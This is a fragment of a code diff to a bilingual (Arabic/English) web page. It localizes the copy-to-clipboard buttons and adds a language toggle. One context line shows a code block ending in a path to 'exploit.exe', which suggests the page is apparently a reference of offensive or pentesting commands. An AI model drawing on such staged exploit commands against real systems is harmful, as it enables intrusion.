-      var code=btn.parentElement.querySelector('code').innerText;
-      navigator.clipboard.writeText(code).then(function(){
-        btn.textContent="نُسخ ✓"; btn.classList.add('done');
-        setTimeout(function(){btn.textContent="نسخ";btn.classList.remove('done');},1400);
-      }).catch(function(){
-        var ta=document.createElement('textarea');ta.value=code;document.body.appendChild(ta);
-        ta.select();try{document.execCommand('copy');}catch(e){}document.body.removeChild(ta);
-        btn.textContent="نُسخ ✓";btn.classList.add('done');
-        setTimeout(function(){btn.textContent="نسخ";btn.classList.remove('done');},1400);
-      });
+  function bindCopyButtons(){
+    document.querySelectorAll('.cmd .copy').forEach(function(btn){
+      btn.onclick = function(){
+        var code=btn.parentElement.querySelector('code').innerText;
+        var dict=I18N[currentLang]||{};
+        var idle=dict['ui.copy']||'Copy';
+        var done=dict['ui.copied']||'Copied ✓';
+        navigator.clipboard.writeText(code).then(function(){
+          btn.textContent=done; btn.classList.add('done');
+          setTimeout(function(){btn.textContent=idle;btn.classList.remove('done');},1400);
+        }).catch(function(){
+          var ta=document.createElement('textarea');ta.value=code;document.body.appendChild(ta);
+          ta.select();try{document.execCommand('copy');}catch(e){}document.body.removeChild(ta);
+          btn.textContent=done;btn.classList.add('done');
+          setTimeout(function(){btn.textContent=idle;btn.classList.remove('done');},1400);
+        });
+      };
     });
-  });
+  }
+  bindCopyButtons();
 
   function toggleNav(){
     document.getElementById('sidebar').classList.toggle('open');
@@ -677,6 +667,13 @@ C:\Users\Public\exploit.exe</code></pre></div>
     window.addEventListener('scroll',scrollHandler);
   }
   bindScrollHighlight('m16');
+
+  document.getElementById('langToggle').addEventListener('click', function(){
+    applyLang(currentLang === 'ar' ? 'en' : 'ar');
+  });
+
+  // Apply saved language on load (AR is already the HTML default)
+  applyLang(currentLang);
 </script>
 </body>
 </html>
